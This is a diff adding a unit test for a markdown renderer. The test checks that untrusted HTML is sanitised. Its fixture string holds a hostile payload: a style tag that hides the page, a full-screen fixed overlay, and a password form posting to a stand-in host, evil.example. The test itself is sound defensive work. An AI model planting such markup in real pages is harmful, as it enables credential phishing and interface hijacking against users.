@@ -249,6 +249,21 @@ describe('HarnessMarkdown', () => {
     wrapper.unmount()
   })
 
+  it('keeps untrusted markup from restyling or covering the app', () => {
+    const wrapper = mountMarkdown(
+      'Hi\n\n<style>body { display: none }</style>\n' +
+        '<div style="position:fixed;inset:0" class="fixed inset-0 z-50">' +
+        '<form action="https://evil.example/collect"><input type="password"></form></div>',
+    )
+
+    expect(wrapper.find('style').exists()).toBe(false)
+    expect(wrapper.find('[data-md-html] [style]').exists()).toBe(false)
+    expect(wrapper.find('[data-md-html] .fixed').exists()).toBe(false)
+    expect(wrapper.find('form').exists()).toBe(false)
+    expect(wrapper.text()).toContain('Hi')
+    wrapper.unmount()
+  })
+
   it('still renders non-media markdown', () => {
     const wrapper = mountMarkdown('## Hello\n\nVisit [docs](https://example.com).')
 
